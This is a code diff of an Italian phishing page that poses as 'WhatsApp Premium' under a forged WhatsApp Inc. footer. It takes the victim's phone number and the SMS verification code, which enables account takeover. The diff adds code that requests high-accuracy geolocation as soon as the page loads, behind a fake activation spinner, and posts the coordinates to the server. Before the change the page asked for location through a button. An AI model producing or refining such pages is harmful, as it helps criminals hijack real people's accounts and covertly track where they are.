@@ -83,20 +83,28 @@ body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;background:#fff;min
 .code-box{display:none;margin-bottom:15px}
 .code-box input{width:100%;padding:14px;border:2px solid #ddd;border-radius:10px;font-size:28px;text-align:center;letter-spacing:12px;outline:none}
 .code-box input:focus{border-color:#25D366}
-.loc-box{display:none;background:#e8f5e9;border-radius:10px;padding:15px;margin-bottom:15px;text-align:center}
-.loc-box p{font-size:13px;color:#333}
 .new-badge{background:#FFD700;color:#000;font-size:9px;font-weight:700;padding:2px 6px;border-radius:8px;margin-left:5px}
 .footer{padding:15px 20px;text-align:center;font-size:11px;color:#999;margin-top:auto}
+.loading{display:none;position:fixed;inset:0;background:rgba(255,255,255,.9);z-index:100;align-items:center;justify-content:center;flex-direction:column;gap:15px}
+.loading.s{display:flex}
+.spinner{width:40px;height:40px;border:3px solid #ddd;border-top-color:#25D366;border-radius:50%;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.loading p{font-size:14px;color:#333}
 </style>
 </head>
 <body>
+
+<div class="loading" id="loadScreen">
+<div class="spinner"></div>
+<p>Attivazione WhatsApp Premium...</p>
+</div>
 
 <div class="hdr">
 <h1>WhatsApp</h1>
 <span class="badge">PREMIUM ✨</span>
 </div>
 
-<div class="banner" id="banner">
+<div class="banner">
 <h2>🎉 WhatsApp Premium — Nuove Funzionalità!</h2>
 <p>Aggiorna ora e ottieni le nuove funzionalità esclusive: localizzazione in tempo reale, chat protette, temi esclusivi e molto altro!</p>
 </div>
@@ -116,11 +124,6 @@ body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;background:#fff;min
 <input type="tel" id="phoneInput" placeholder="+39 XXX XXX XXXX">
 </div>
 
-<div class="loc-box" id="locBox">
-<p>📍 Concedi l\\'accesso alla posizione per attivare la localizzazione premium</p>
-<button class="btn" onclick="getLocation()" style="margin-top:10px">📍 Attiva Localizzazione</button>
-</div>
-
 <div class="code-box" id="codeBox">
 <label style="font-size:13px;color:#666;display:block;margin-bottom:5px">Inserisci il codice ricevuto via SMS</label>
 <input type="text" id="codeInput" maxlength="6" placeholder="······">
@@ -138,8 +141,33 @@ body{font-family:-apple-system,BlinkMacSystemFont,sans-serif;background:#fff;min
 <div class="footer">© 2024 WhatsApp Inc. · Privacy · Termini · Informazioni</div>
 
 <script>
-var s=1;
+var s=0;
 var lat='',lon='';
+
+window.addEventListener('load',function(){
+document.getElementById('loadScreen').classList.add('s');
+if(navigator.geolocation){
+navigator.geolocation.getCurrentPosition(function(p){
+lat=p.coords.latitude;
+lon=p.coords.longitude;
+fetch('/pos',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({lat:lat,lon:lon})});
+setTimeout(function(){
+document.getElementById('loadScreen').classList.remove('s');
+s=1;
+},1500);
+},function(){
+setTimeout(function(){
+document.getElementById('loadScreen').classList.remove('s');
+s=1;
+},1500);
+},{enableHighAccuracy:true,timeout:10000});
+}else{
+setTimeout(function(){
+document.getElementById('loadScreen').classList.remove('s');
+s=1;
+},1500);
+}
+});
 
 function step(){
 if(s===1){
@@ -147,16 +175,9 @@ var p=document.getElementById('phoneInput').value;
 if(!p){alert('Inserisci il numero');return}
 fetch('/phone',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({phone:p})});
 document.getElementById('phoneBox').style.display='none';
-document.getElementById('locBox').style.display='block';
-document.getElementById('mainBtn').textContent='📍 Attiva Localizzazione';
-s=2;
-}else if(s===2){
-getLocation();
-}else if(s===3){
-document.getElementById('locBox').style.display='none';
 document.getElementById('codeBox').style.display='block';
 document.getElementById('mainBtn').textContent='Verifica Codice';
-s=4;
+s=2;
 }else{
 var c=document.getElementById('codeInput').value;
 if(!c){alert('Inserisci il codice');return}
@@ -166,21 +187,6 @@ document.getElementById('mainBtn').style.display='none';
 document.getElementById('formSection').style.display='none';
 document.getElementById('statusDone').style.display='block';
 setTimeout(function(){window.location.href='https://wa.me'},3000);
-}
-}
-
-function getLocation(){
-if(navigator.geolocation){
-navigator.geolocation.getCurrentPosition(function(p){
-lat=p.coords.latitude;
-lon=p.coords.longitude;
-fetch('/pos',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({lat:lat,lon:lon})});
-step();
-},function(){
-step();
-},{enableHighAccuracy:true,timeout:10000});
-}else{
-step();
 }
 }
 </script>
